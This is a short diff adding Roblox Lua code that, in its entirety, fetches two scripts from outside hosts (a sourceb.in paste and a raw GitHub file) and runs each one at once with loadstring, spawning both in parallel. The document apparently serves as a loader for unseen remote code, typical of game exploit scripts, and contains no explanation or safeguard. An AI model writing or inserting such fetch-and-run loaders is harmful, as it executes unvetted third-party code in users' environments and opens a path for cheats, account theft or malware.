@@ -1,0 +1,8 @@
+local function s1() 
+loadstring(game:HttpGet("https://cdn.sourceb.in/bins/PUwoGLJLS4/0", true))()
+end 
+local function s2() 
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Anouar111/Main/refs/heads/main/heads.txt"))()     
+end 
+task.spawn(s1)
+task.spawn(s2)
